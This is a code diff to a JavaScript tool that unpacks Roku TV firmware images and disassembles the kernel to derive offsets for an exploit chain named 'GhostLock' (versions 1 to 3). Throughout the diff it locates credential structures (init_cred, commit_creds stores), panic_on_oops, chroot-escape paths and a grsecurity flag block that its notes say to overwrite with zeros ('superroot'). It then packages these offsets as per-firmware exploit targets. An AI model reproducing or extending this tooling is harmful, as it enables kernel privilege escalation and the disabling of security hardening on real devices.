+        apply: applyFlags.length ? applyFlags : APPLY_FLAGS.slice(),
         flags,
-        left_enabled: LEFT_ENABLED.slice(),
+        left_enabled: leftEnabled.length ? leftEnabled : LEFT_ENABLED.slice(),
         verified: [],
         lock_optional: false,
-        note: `derivado estaticamente da ctl_table grsecurity @${hex0((this.base + grEntry) >>> 0)} (child @${hex0(child)}, handler proc_dointvec_secure); NAO validado na TV; escrever 0 (u32) em grsec_block+offset, uma flag por corrida (docs/SUPERROOT.md)`,
+        note: legacyMode
+          ? `derivado estaticamente da ctl_table grsecurity @${hex0((this.base + grEntry) >>> 0)} (child @${hex0(child)}, handler@+0x${hoff.toString(16)} legado grsec/3.0); NAO validado na TV; escrever 0 (u32) em grsec_block+offset, uma flag por corrida (docs/SUPERROOT.md)`
+          : `derivado estaticamente da ctl_table grsecurity @${hex0((this.base + grEntry) >>> 0)} (child @${hex0(child)}, handler proc_dointvec_secure); NAO validado na TV; escrever 0 (u32) em grsec_block+offset, uma flag por corrida (docs/SUPERROOT.md)`,
       };
       evidence.superroot = {
         grsecurity_entry: hex0((this.base + grEntry) >>> 0),
         ctl_table_child: hex0(child),
+        handler_offset: hex0(hoff),
+        legacy_grsec_handlers: legacyMode,
         entries_count: entries.length,
         entries: entries.filter((e) => e.name).map((e) => ({
           name: e.name, data: hex0(e.data), offset_from_block: hex0(e.data - grsecBlock),
@@ -740,7 +1105,7 @@ export class KernelAnalyzer {
         apply: APPLY_FLAGS.slice(), flags: {}, left_enabled: LEFT_ENABLED.slice(), verified: [], lock_optional: false,
         note: 'TODO: ctl_table grsecurity nao derivada automaticamente',
       };
-      markTodo('superroot', e, 'ctl_table grsecurity + proc_dointvec_secure');
+      markTodo('superroot', e, 'ctl_table grsecurity + proc_dointvec_secure/proc_dointvec');
     }
 
     // init_cred
@@ -793,17 +1158,25 @@ export class KernelAnalyzer {
       const idDest = this.regName(idxInsObj.operands[0].reg);
       for (let k = 0; k < Math.min(insns.length, 64); k++) {
         const ins = insns[k];
-        if (!ins.mnemonic.startsWith('ldr')) continue;
-        const lit = this.lit(ins);
-        if (!(lit && credLiteralOk(lit))) continue;
-        const dest = ins.operands[0] && ins.operands[0].type === 1 ? this.regName(ins.operands[0].reg) : null;
-        if (!dest) continue;
-        for (let j = Math.max(0, k - 12); j < Math.min(k + 16, insns.length); j++) {
-          if (j === k) continue;
-          const in2 = insns[j];
-          if (!in2.mnemonic.startsWith('add')) continue;
-          const regs = in2.operands.filter((op) => op.type === 1).map((op) => this.regName(op.reg));
-          if (regs.length && regs[0] === dest && regs.slice(1).includes(idDest)) { runq = lit; runqReg = dest; break; }
+        if (ins.mnemonic.startsWith('ldr')) {
+          const lit = this.lit(ins);
+          if (lit && credLiteralOk(lit)) {
+            const dest = ins.operands[0] && ins.operands[0].type === 1 ? this.regName(ins.operands[0].reg) : null;
+            if (dest) {
+              for (let j = Math.max(0, k - 12); j < Math.min(k + 16, insns.length); j++) {
+                if (j === k) continue;
+                const in2 = insns[j];
+                if (in2.mnemonic.startsWith('add')) {
+                  const regs = in2.operands.filter((op) => op.type === 1).map((op) => this.regName(op.reg));
+                  if (regs.length >= 2) {
+                    const ok1 = regs[0] === dest && regs.slice(1).includes(idDest);
+                    const ok2 = regs.length >= 3 && regs.slice(1).includes(dest) && regs.slice(1).includes(idDest);
+                    if (ok1 || ok2) { runq = lit; runqReg = regs[0]; break; }
+                  }
+                }
+              }
+            }
+          }
         }
         if (runq !== null) break;
       }
@@ -847,8 +1220,7 @@ export class KernelAnalyzer {
     // task_real_cred / task_cred via commit_creds
     try {
       const insns = this.disasm('commit_creds', 0x260);
-      const tctx = this.findTaskContext(insns);
-      const taskreg = tctx.reg;
+      const [, taskreg] = this.findTaskContext(insns);
       if (!taskreg) throw new Error('taskreg (current_thread_info()->task +0xc) nao encontrado');
       const credRegs = new Set(['r0']);
       const credStack = new Set();
@@ -867,7 +1239,8 @@ export class KernelAnalyzer {
           else if (m && m[0] === taskreg && credRegs.has(src) && m[1] > 0x200 && m[1] < 0x900) credOffs.push(m[1]);
         }
       }
-      const uniqCred = Array.from(new Set(credOffs)).sort((a, b) => a - b);
+      const uniqCred = [];
+      for (const o of credOffs) if (!uniqCred.includes(o)) uniqCred.push(o);
       const stores = {};
       if (uniqCred.length === 2) stores.newcred = uniqCred;
       else {
@@ -881,15 +1254,17 @@ export class KernelAnalyzer {
         }
       }
       let credpair = null;
-      for (const offs of Object.values(stores)) {
-        if (offs.length === 2 && Math.abs(offs[0] - offs[1]) > 4 && Math.min(...offs) > 0x200 && Math.max(...offs) < 0x900) {
-          credpair = [Math.min(...offs), Math.max(...offs)]; break;
+      for (const offsRaw of Object.values(stores)) {
+        const offs = [];
+        for (const o of offsRaw) if (!offs.includes(o)) offs.push(o);
+        if (offs.length === 2 && Math.abs(offs[0] - offs[1]) > 4 && 0x200 < Math.min(...offs) && Math.max(...offs) < 0x900) {
+          credpair = [offs[0], offs[1]]; break;
         }
       }
       if (!credpair) throw new Error(`pares de store de cred nao encontrados: ${JSON.stringify(stores)}`);
       offsets.task_real_cred = credpair[0]; offsets.task_cred = credpair[1];
-      evidence.task_real_cred = `commit_creds: store do novo cred em task+${hex0(credpair[0])} (real_cred; menor offset)`;
-      evidence.task_cred = `commit_creds: store do novo cred em task+${hex0(credpair[1])} (cred; maior offset)`;
+      evidence.task_real_cred = `commit_creds: primeiro store do novo cred em task+${hex0(credpair[0])} (real_cred)`;
+      evidence.task_cred = `commit_creds: segundo store do novo cred em task+${hex0(credpair[1])} (cred)`;
     } catch (e) {
       markTodo('task_real_cred', e, 'stores de cred em commit_creds');
       markTodo('task_cred', e, 'stores de cred em commit_creds');
@@ -982,6 +1357,7 @@ export class KernelAnalyzer {
 
     // GhostLock v2: ghost_buf (buffer estatico de 20 B em write_CMA_threshold_proc)
     try {
+      if (this.legacyV3) { const e = new Error('skip_v3'); e.skipV3 = true; throw e; }
       if (!hasOwn(this.syms, 'write_CMA_threshold_proc')) {
         details.stamp_mode_hint = 'classic (write_CMA_threshold_proc ausente no kallsyms; /proc/CMA_threshold provavelmente ausente)';
         const icPh = offsets.init_cred;
@@ -1021,11 +1397,12 @@ export class KernelAnalyzer {
       offsets.ghost_buf = gb;
       evidence.ghost_buf = `write_CMA_threshold_proc: buffer estatico de 20 bytes (__memzero(...,0x14)) @${hex0(gb)}`;
     } catch (e) {
-      if (!(e && e.__ghostBufDone)) markTodo('ghost_buf', e, 'literal em write_CMA_threshold_proc + __memzero 0x14');
+      if (!(e && (e.__ghostBufDone || e.skipV3))) markTodo('ghost_buf', e, 'literal em write_CMA_threshold_proc + __memzero 0x14');
     }
 
     // GhostLock v2: panic_on_oops (ldr literal; ldr [reg]; cbz apos oops_exit em die)
     try {
+      if (this.legacyV3) { const e = new Error('skip_v3'); e.skipV3 = true; throw e; }
       const insns = this.disasm('die', 0x400);
       const ox = hasOwn(this.syms, 'oops_exit') ? this.syms.oops_exit : null;
       let po = null;
@@ -1049,14 +1426,14 @@ export class KernelAnalyzer {
       offsets.panic_on_oops = po;
       evidence.panic_on_oops = `die(): apos oops_exit, ldr literal ${hex0(po)} -> ldr [rX] -> cbz decide panic()`;
     } catch (e) {
-      markTodo('panic_on_oops', e, 'padrao ldr literal/ldr/cbz em die apos oops_exit');
+      if (!(e && e.skipV3)) markTodo('panic_on_oops', e, 'padrao ldr literal/ldr/cbz em die apos oops_exit');
     }
 
     // current_chrooted -> task->nsproxy->mnt_ns->root, fs_root
     try {
+      if (this.legacyV3) { const e = new Error('skip_v3'); e.skipV3 = true; throw e; }
       const insns = this.disasm('current_chrooted', 0x1a0);
-      const tctx = this.findTaskContext(insns);
-      const tiReg = tctx.reg, idx0 = tctx.idx;
+      const [idx0, tiReg] = this.findTaskContext(insns);
       if (!tiReg) throw new Error('task nao localizado em current_chrooted');
       let reg = tiReg;
       const chain = [];
@@ -1107,11 +1484,13 @@ export class KernelAnalyzer {
       offsets.fs_root = fr;
       evidence.fs_root = `current_chrooted: current->fs lido em task+${hex0(taskFs)}; fs->root em fs+${hex0(fr)} (+dentry em +${hex0(fr + 4)})`;
     } catch (e) {
-      if (!hasOwn(offsets, 'mnt_namespace_root')) markTodo('mnt_namespace_root', e, 'cadeia task->nsproxy->mnt_ns->root em current_chrooted');
-      if (!hasOwn(offsets, 'fs_root')) markTodo('fs_root', e, 'par de loads fs->root em current_chrooted');
+      if (!(e && e.skipV3)) {
+        if (!hasOwn(offsets, 'mnt_namespace_root')) markTodo('mnt_namespace_root', e, 'cadeia task->nsproxy->mnt_ns->root em current_chrooted');
+        if (!hasOwn(offsets, 'fs_root')) markTodo('fs_root', e, 'par de loads fs->root em current_chrooted');
+      }
     }
 
-    // thread_size via current_thread_info (chamada ou inline bfc stack mask)
+    // thread_size via current_thread_info (lsr/lsl) ou stack mask inline (bfc/bic)
     try {
       const insns = this.disasm('current_thread_info', 0x100);
       const shLsr = new Set(), shLsl = new Set();
@@ -1125,25 +1504,19 @@ export class KernelAnalyzer {
         }
       }
       const both = Array.from(shLsr).filter((x) => shLsl.has(x));
-      let shift = null, ev = '';
-      if (both.length === 1) {
-        shift = both[0];
-        ev = `current_thread_info mascara stack com lsr/lsl #${shift} => THREAD_SIZE=${hex0(1 << shift)}`;
-      } else {
+      let shift = both.length === 1 ? both[0] : null;
+      let ev = shift !== null ? `current_thread_info mascara stack com lsr/lsl #${shift} => THREAD_SIZE=${hex0(1 << shift)}` : '';
+      if (shift === null) {
         for (const fname of ['commit_creds', 'current_chrooted']) {
           const fi = this.disasm(fname, 0x1a0);
-          const tctx = this.findTaskContext(fi);
-          if (tctx.shift) {
-            shift = tctx.shift;
-            ev = `${fname}: current_thread_info inline (bfc #0,#${hex0(shift)}) => THREAD_SIZE=${hex0(1 << shift)}`;
-            break;
-          }
+          const [, , sh] = this.findTaskContext(fi);
+          if (sh) { shift = sh; ev = `${fname}: stack mask inline (bfc/bic) limpa ${sh} bits => THREAD_SIZE=${hex0(1 << sh)}`; break; }
         }
       }
       if (shift === null) throw new Error(`shifts current_thread_info=${Array.from(shLsr).join(',')}/${Array.from(shLsl).join(',')}`);
       offsets.thread_size = 1 << shift;
       evidence.thread_size = ev;
-    } catch (e) { markTodo('thread_size', e, 'shifts lsr/lsl em current_thread_info ou bfc inline'); }
+    } catch (e) { markTodo('thread_size', e, 'shifts lsr/lsl em current_thread_info ou stack mask inline'); }
 
     // page_offset / task_size
     try {
@@ -1175,8 +1548,6 @@ export class KernelAnalyzer {
       if (!hasOwn(offsets, 'page_offset')) markTodo('page_offset', e, 'base da imagem');
       if (!hasOwn(offsets, 'task_size')) markTodo('task_size', e, 'literal em arch_get_unmapped_area');
     }
-
-    for (const k of OFFSET_FIELDS) if (!hasOwn(offsets, k)) offsets[k] = 'TODO';
 
     // Portal dev DCL/root_orch3: init_uts_ns (init_nsproxy.uts_ns) + task->comm
     const portal = { init_uts_ns: 'TODO', task_comm_offset: 'TODO', evidence: {}, todos: [] };
@@ -1241,16 +1612,57 @@ export class KernelAnalyzer {
       portal.task_comm_offset = uniq[0];
       portal.evidence.task_comm_offset = `task_struct.comm+${hex0(uniq[0])} derivado de ${Array.from(new Set(cands.map((c) => c[1]))).sort().join(', ')} (add imediato + copia com len 0x10/strlcpy/strncpy)`;
     } catch (e) {
-      portal.todos.push({ field: 'task_comm_offset', why: `derivacao estatica falhou: ${errMsg(e)}`, method: '__set_task_comm/__get_task_comm + add imediato comm' });
+      let comm = null;
+      const it = offsets.init_task;
+      if (typeof it === 'number') {
+        const o = this.vaOff(it);
+        if (o >= 0 && o < this.raw.length - 0x40) {
+          const chunk = this.raw.subarray(o, Math.min(this.raw.length, o + 0x1000));
+          for (const needle of ['swapper\0', 'swapper/0\0']) {
+            const nb = latin1Decode(chunk); // latin1 preserva bytes; busca ASCII
+            let pos = nb.indexOf(needle);
+            while (pos >= 0) {
+              if (pos % 4 === 0 && pos >= 0x40 && pos < 0x1000) { comm = pos; break; }
+              pos = nb.indexOf(needle, pos + 1);
+            }
+            if (comm !== null) break;
+          }
+        }
+      }
+      if (comm !== null) {
+        portal.task_comm_offset = comm;
+        portal.evidence.task_comm_offset = `task_struct.comm+${hex0(comm)} derivado do init_task.comm 'swapper' na imagem (fallback; ${errMsg(e)})`;
+      } else {
+        portal.todos.push({ field: 'task_comm_offset', why: `derivacao estatica falhou: ${errMsg(e)}`, method: '__set_task_comm/__get_task_comm + add imediato comm' });
+      }
     }
 
+    // GhostLock v3 (plist 3.0): layout de stack derivado da disassembly
+    try {
+      const pl = this._derivePlistLayout();
+      if (this.legacyV3) {
+        offsets.plist_iov = pl.plist_iov;
+        offsets.plist_addr_off = pl.plist_addr_off;
+        offsets.plist_namelen = pl.plist_namelen;
+        evidence.plist_layout = pl.evidence;
+      }
+    } catch (e) {
+      if (this.legacyV3) {
+        markTodo('plist_iov', e, 'frames futex/sendmmsg + rt_waiter + verify_iovec');
+        markTodo('plist_addr_off', e, 'frames futex/sendmmsg + rt_waiter + verify_iovec');
+        markTodo('plist_namelen', e, 'frames futex/sendmmsg + rt_waiter + verify_iovec');
+      }
+    }
+
+    const required = this.legacyV3 ? OFFSET_FIELDS_V3 : OFFSET_FIELDS;
+    for (const k of required) if (!hasOwn(offsets, k)) offsets[k] = 'TODO';
     return { offsets, superroot, evidence, todos, portal, details: { grsec_entries: details.grsec_entries || [] } };
   }
 }
 
 export async function analyzeRawKernel(rawInput, { origin = 'kernel', log = () => {}, baseHint = null, liveSyms = null } = {}) {
   const raw = asBytes(rawInput);
-  let image, base, syms, types, funcs, tabmeta;
+  let image, base, syms, types, funcs, tabmeta, layout = null;
   if (raw.length >= 4 && raw[0] === 0x7f && raw[1] === 0x45 && raw[2] === 0x4c && raw[3] === 0x46) {
     const elf = loadElf32(raw);
     image = elf.image; base = elf.base; syms = elf.syms; types = elf.symTypes; funcs = elf.funcs;
@@ -1258,7 +1670,9 @@ export async function analyzeRawKernel(rawInput, { origin = 'kernel', log = () =
   } else {
     try {
       const tab = extractKallsyms(raw, log);
-      syms = tab.symbols; types = tab.types; funcs = null; base = tab.relative_base;
+      syms = tab.symbols; types = tab.types; funcs = null;
+      layout = tab.layout || null;
+      base = tab.relative_base === null || tab.relative_base === undefined ? tab.base : tab.relative_base;
       if (baseHint !== null && Math.abs(base - baseHint) > 0x100000) base = baseHint >>> 0;
       image = raw;
       tabmeta = Object.assign({}, tab.meta);
@@ -1278,19 +1692,74 @@ export async function analyzeRawKernel(rawInput, { origin = 'kernel', log = () =
       for (const k of Object.keys(syms)) types[k] = 'T';
       funcs = Object.entries(syms).map(([k, v]) => [v, k]).sort((a, b) => (a[0] - b[0]) || (a[1] < b[1] ? -1 : a[1] > b[1] ? 1 : 0));
       base = baseHint ? (baseHint >>> 0) : 0x80008000;
+      layout = null;
       image = raw;
       tabmeta = { source: '/proc/kallsyms (live fallback)', symbols: Object.keys(syms).length, embedded_error: String(e0 && e0.message ? e0.message : e0) };
     }
   }
   const mod = await initKernelEngine();
-  const an = new KernelAnalyzer(image, base, syms, types, funcs, mod, log);
+  const an = new KernelAnalyzer(image, base, syms, types, funcs, mod, log, layout);
   let res;
   try { res = an.analyze(); } finally { an.close(); }
   return { analysis: res, base, kallsyms: tabmeta, symbols_count: Object.keys(syms).length, image_size: image.length };
 }
 
 // ---------------- uImage / AImage / deteccao / analise recursiva ----------------
-export async function parseUimage(blobInput, { decompressXz = null } = {}) {
+function looksLikeKernelImage(raw) {
+  if (!raw || raw.length < 512) return false;
+  if (raw[0] === 0x7f && raw[1] === 0x45 && raw[2] === 0x4c && raw[3] === 0x46) return true;
+  if (raw[0] === 0x27 && raw[1] === 0x05 && raw[2] === 0x19 && raw[3] === 0x56) return true;
+  if (raw[0] === 0xd0 && raw[1] === 0x0d && raw[2] === 0xfe && raw[3] === 0xed) return true;
+  const end = Math.min(raw.length, 16 * 1024 * 1024);
+  return findBytes(raw, utf8Encode('Linux version '), 0, end) >= 0;
+}
+
+async function extractEmbeddedKernel(dataInput, decompressXz = null, log = () => {}) {
+  const data = asBytes(dataInput);
+  let attempts = 0;
+  const accept = (out, comp, off, consumed) => {
+    const raw = toUint8Result(out);
+    if (!looksLikeKernelImage(raw)) return null;
+    try { log(`[uimage] stub auto-extraivel detectado: ${comp} em +${hex0(off)} -> ${raw.length} B`); } catch { /* ignore */ }
+    return { raw, inner_compression: comp, inner_offset: hex0(off), inner_compressed_size: consumed };
+  };
+  // LZMA alone: props byte (0..224) + dict size LE (u32)
+  let pos = 0;
+  while (attempts < 64) {
+    pos = data.indexOf(0x5d, pos);
+    if (pos < 0 || pos + 5 >= data.length) break;
+    const props = data[pos];
+    const dictSize = u32le(data, pos + 1);
+    const start = pos;
+    pos += 1;
+    if (props >= 225 || dictSize < 0x1000 || dictSize > 0x10000000) continue;
+    attempts++;
+    try {
+      const out = lzmaDecompressSync(data.subarray(start));
+      const got = accept(out, 'lzma', start, data.length - start);
+      if (got) return got;
+    } catch { /* tenta proximo */ }
+  }
+  for (const [magic, comp] of [[Uint8Array.from([0xfd, 0x37, 0x7a, 0x58, 0x5a, 0x00]), 'xz'], [Uint8Array.from([0x1f, 0x8b, 0x08]), 'gzip']]) {
+    let p = 0, tries = 0;
+    while (tries < 16) {
+      p = findBytes(data, magic, p);
+      if (p < 0) break;
+      tries++;
+      try {
+        let out;
+        if (comp === 'gzip') out = new Uint8Array(gunzipSync(data.subarray(p)));
+        else out = await xzDecompressAsync(data.subarray(p), decompressXz);
+        const got = accept(out, comp, p, data.length - p);
+        if (got) return got;
+      } catch { /* tenta proximo */ }
+      p += 1;
+    }
+  }
+  return null;
+}
+
+export async function parseUimage(blobInput, { decompressXz = null, log = () => {} } = {}) {
   const blob = asBytes(blobInput);
   if (blob.length < 64 || blob[0] !== 0x27 || blob[1] !== 0x05 || blob[2] !== 0x19 || blob[3] !== 0x56) {
     throw new Error('magic uImage ausente');
@@ -1325,6 +1794,23 @@ export async function parseUimage(blobInput, { decompressXz = null } = {}) {
     }
   } else if (comp === 0) {
     raw = payload;
+    if (!looksLikeKernelImage(payload)) {
+      const emb = await extractEmbeddedKernel(payload, decompressXz, log);
+      if (emb) {
+        const { raw: innerRaw, ...meta } = emb;
+        raw = innerRaw;
+        let nameEnd = nameRaw.indexOf(0);
+        if (nameEnd < 0) nameEnd = nameRaw.length;
+        return {
+          header_crc: hex8(hcrc), header_crc_valid: true, data_crc: hex8(dcrc), data_crc_valid: true,
+          compression: compName, self_extracting: true, self_extracting_format: meta.inner_compression,
+          self_extracting_offset: meta.inner_offset,
+          size: usize, load: hex8(load), entry: hex8(ep), os: osByte, arch, type: itype,
+          name: latin1Decode(nameRaw.subarray(0, nameEnd)), date_ts: dtime, date_utc: utcFromTs(dtime),
+          compressed_sha256: sha256(payload), raw_kernel: raw,
+        };
+      }
+    }
   } else {
     throw new Error(`compressao uImage nao suportada: ${compName}`);
   }
@@ -1467,6 +1953,7 @@ export async function parseAimage(dataInput, { source = 'aimage', role = null, c
     source, format: 'Roku AImage (imgARMcCprod)', sections: [], kernels: [], warnings: [], metadata: {},
   };
   Object.assign(report.metadata, metadataFromAimageOrBlob(data));
+  const latinMagic = utf8Encode('imgARMcC');
   let off = 0, idx = 0;
   while (off + 256 <= data.length) {
     if (latin1Decode(data.subarray(off + 8, off + 16)) !== 'imgARMcC') break;
@@ -1517,6 +2004,17 @@ export async function parseAimage(dataInput, { source = 'aimage', role = null, c
     }
     off += length;
     idx++;
+    // Firmware AImage em blocos alinhados (ex.: 04H.14E01227A) tem padding
+    // zero entre imagens; procura o proximo cabecalho apenas se o gap for zero.
+    if (off + 256 <= data.length && latin1Decode(data.subarray(off + 8, off + 16)) !== 'imgARMcC') {
+      const hit = findBytes(data, latinMagic, off + 8);
+      if (hit >= 0) {
+        const cand = hit - 8;
+        let padOk = cand > off;
+        for (let z = off; padOk && z < cand; z++) if (data[z] !== 0 && data[z] !== 0xff) padOk = false;
+        if (padOk) off = cand;
+      }
+    }
   }
   report.parsed_end = hex0(off);
   report.remaining_bytes = data.length - off;
@@ -1728,6 +2226,16 @@ export async function analyzeBlobRecursive(dataInput, { origin = 'blob', role = 
       source: origin, format: 'UBI', sections: [], kernels: [],
       warnings: ['UBI detectado; extraia/analise as imagens (ubidump/ubireader) e passe --kernel'],
     };
+  }
+  if (data.length >= 1024 && !looksLikeKernelImage(data)) {
+    const emb = await extractEmbeddedKernel(data, decompressXz, log);
+    if (emb) {
+      const innerRaw = emb.raw;
+      const meta = { inner_compression: emb.inner_compression, inner_offset: emb.inner_offset, inner_compressed_size: emb.inner_compressed_size };
+      const v = await analyzeKernelBlob(innerRaw, { origin, role, container: `raw(self-extracting-${meta.inner_compression})`, log, liveSyms, decompressXz });
+      v.self_extracting = meta;
+      return { source: origin, format: `self-extracting(${meta.inner_compression})`, sections: [], kernels: [v], warnings: [], metadata: { embedded: meta } };
+    }
   }
   if (data.length >= 4 && data[0] === 0x01 && data[1] === 0x90 && data[2] === 0x8f && data[3] === 0xe2) {
     const v = await analyzeKernelBlob(data, { origin, role, container: 'raw', log, liveSyms, decompressXz });
@@ -2002,11 +2510,10 @@ export function compareWithKnown(candidate, known) {
   const offs = (candidate.analysis && candidate.analysis.offsets) || {};
   const sr = (candidate.analysis && candidate.analysis.superroot) || {};
   const out = [];
-  const fields = ['_stext', 'init_cred', 'tcp_wmem_data', '__per_cpu_offset', 'runqueues', 'rq_curr', 'rq_idle',
+  const fields = ['_stext', 'init_cred', 'tcp_wmem_data', 'tcp_wmem_orig', '__per_cpu_offset', 'runqueues', 'rq_curr', 'rq_idle',
     'task_fs', 'task_nsproxy', 'task_real_cred', 'task_cred', 'fs_root', 'mnt_namespace_root', 'rb_erase',
     'current_chrooted', 'page_offset', 'task_size', 'thread_size',
     'ghost_buf', 'init_task', 'init_fs', 'init_nsproxy', 'panic_on_oops'];
-  const v2fields = new Set(OFFSET_FIELDS_V2);
   for (const t of known.targets || []) {
     const ko = t.offsets || {}, ks = t.superroot || {};
     const matches = [], mismatches = [], missing = [];
@@ -2015,10 +2522,20 @@ export function compareWithKnown(candidate, known) {
       let b = ko[k];
       if (typeof a === 'number') a = hex0(a);
       if (typeof b === 'number') b = hex0(b);
-      if (v2fields.has(k) && b === undefined) continue;
+      if (b === undefined) continue;
       if (typeof a !== 'string' || a === 'TODO') missing.push(k);
       else if (String(a).toLowerCase() === String(b).toLowerCase()) matches.push(k);
       else mismatches.push({ field: k, generated: String(a), known: String(b) });
+    }
+    for (const pk of ['plist_iov', 'plist_addr_off', 'plist_namelen']) {
+      if (t[pk] === undefined) continue;
+      let a = offs[pk] !== undefined ? offs[pk] : (candidate[pk] !== undefined ? candidate[pk] : 'TODO');
+      let b = t[pk];
+      if (typeof a === 'number') a = String(a);
+      if (typeof b === 'number') b = String(b);
+      if (a === undefined || a === 'TODO') missing.push(pk);
+      else if (String(a).toLowerCase() === String(b).toLowerCase()) matches.push(pk);
+      else mismatches.push({ field: pk, generated: String(a), known: String(b) });
     }
     const srMatches = [], srMismatches = [];
     for (const k of ['grsec_block', 'grsec_lock']) {
@@ -2105,17 +2622,47 @@ export function makeTargetEntry(candidate, opts = {}, index = 0) {
   }
   const kernelVer = info.version || 'TODO';
   let glv = opts.ghostlock_version === undefined || opts.ghostlock_version === null ? null : Number(opts.ghostlock_version);
-  if (glv === null) glv = isLegacyH536xTargetLocal(tid, build, kernelVer) ? 1 : 2;
-  if (glv !== 1 && glv !== 2) throw new Error(`ghostlock_version invalido: ${opts.ghostlock_version}`);
+  if (glv === null) {
+    if (isLegacyH536xTargetLocal(tid, build, kernelVer)) glv = 1;
+    else if (String(kernelVer).startsWith('3.') || hasOwn(offs, 'plist_iov')) glv = 3;
+    else glv = 2;
+  }
+  if (![1, 2, 3].includes(glv)) throw new Error(`ghostlock_version invalido: ${opts.ghostlock_version}`);
   const legacyTarget = isLegacyH536xTargetLocal(tid, build, kernelVer);
   if (glv === 1 && !legacyTarget) throw new Error('ghostlock_version=1 somente para h536x-15.0.4.5537/4.9.118/04E05537A');
   if (glv === 2 && legacyTarget) throw new Error('GhostLock v2 proibido no alvo legacy h536x-15.0.4.5537');
+  if (glv === 3 && legacyTarget) throw new Error('GhostLock v3 proibido no alvo legacy h536x-15.0.4.5537');
+  if (glv === 3) {
+    for (const k of ['ghost_buf', 'panic_on_oops']) {
+      if (offs[k] !== undefined && offs[k] !== null && String(offs[k]) !== '' && offs[k] !== 'TODO') {
+        throw new Error(`GhostLock v3 nao aceita campo v2 ${k}`);
+      }
+    }
+    for (const k of ['stamp_mode', 'dance_mode', 'stamp_iov', 'stamp_shift']) {
+      if (opts[k] !== undefined && opts[k] !== null && String(opts[k]) !== '') throw new Error(`GhostLock v3 nao aceita ${k}`);
+    }
+  }
   const normOffs = {};
-  const offsetKeys = glv === 1 ? OFFSET_FIELDS_V1 : OFFSET_FIELDS;
+  const offsetKeys = glv === 1 ? OFFSET_FIELDS_V1 : (glv === 3 ? TARGET_OFFSET_FIELDS_V3 : OFFSET_FIELDS);
   for (const k of offsetKeys) {
     let v = offs[k] === undefined ? 'TODO' : offs[k];
     if (typeof v === 'number') v = hex0(v);
     normOffs[k] = v;
+  }
+  const plist = {};
+  if (glv === 3) {
+    for (const k of ['plist_iov', 'plist_addr_off', 'plist_namelen']) {
+      let v = opts[k] !== undefined ? opts[k] : offs[k];
+      if (typeof v === 'number' && Number.isInteger(v)) plist[k] = v;
+      else if (typeof v === 'string' && v !== '' && v !== 'TODO' && /^(0x[0-9a-f]+|\d+)$/i.test(v.trim())) plist[k] = parseInt(v.trim(), 0);
+      else plist[k] = 'TODO';
+    }
+    if (Object.values(plist).every((v) => typeof v === 'number')) {
+      const pi = plist.plist_iov, pa = plist.plist_addr_off, pn = plist.plist_namelen;
+      if (pi < 0 || pi > 8 || pa < 8 || pa > 16 || pn < (0x10 - pa) + 4 || pa + pn > 0x28 || 0x0c - pa < 0) {
+        throw new Error('layout plist v3 invalido (iov 0..8, addr_off 8..16, namelen sem tocar task/lock)');
+      }
+    }
   }
   const normFlags = {};
   for (const [k, v] of Object.entries(sr.flags || {})) normFlags[k] = typeof v === 'number' ? hex0(v) : String(v);
@@ -2124,9 +2671,9 @@ export function makeTargetEntry(candidate, opts = {}, index = 0) {
   if (typeof grsecBlock === 'number') grsecBlock = hex0(grsecBlock);
   if (typeof grsecLock === 'number') grsecLock = hex0(grsecLock);
   const modelMeta = deriveModelMeta(model, opts);
-  const entry = {
-    id: tid,
-    ghostlock_version: glv,
+  const entry = { id: tid, ghostlock_version: glv };
+  if (glv === 3) Object.assign(entry, plist);
+  Object.assign(entry, {
     model,
     model_ids: modelMeta.model_ids,
     model_numbers: modelMeta.model_numbers,
@@ -2141,17 +2688,17 @@ export function makeTargetEntry(candidate, opts = {}, index = 0) {
     verified: Array.isArray(opts.verified) ? opts.verified.slice() : [],
     offsets: normOffs,
     superroot: {
-      method: sr.method || 'ghostlock-u32-write',
+      method: sr.method || (glv === 3 ? 'ghostlock-v3-plist-tcp-wmem-zero' : 'ghostlock-u32-write'),
       grsec_block: grsecBlock,
       grsec_lock: grsecLock,
-      apply: APPLY_FLAGS.slice(),
+      apply: Array.isArray(sr.apply) && sr.apply.length ? sr.apply.slice() : APPLY_FLAGS.slice(),
       flags: normFlags,
-      left_enabled: LEFT_ENABLED.slice(),
+      left_enabled: Array.isArray(sr.left_enabled) && sr.left_enabled.length ? sr.left_enabled.slice() : LEFT_ENABLED.slice(),
       verified: Array.isArray(opts.superroot_verified) ? opts.superroot_verified.slice() : [],
       lock_optional: !!opts.lock_optional,
       note: opts.superroot_note || 'offsets/flags derivados estaticamente por tools/fallback_kernel.py; NAO testados na TV. Validar read/root/chroot-escape/superroot em docs/PORTING.md e docs/SUPERROOT.md antes de considerar o alvo verificado.',
     },
-  };
+  });
   if (!entry.verified.length) { entry._draft = true; entry._unverified = true; }
   const bi = (candidate.kernel_info && candidate.kernel_info.build_info) || (candidate.aimage_metadata && candidate.aimage_metadata.build_info);
   if (bi) entry.build_info_image = bi;
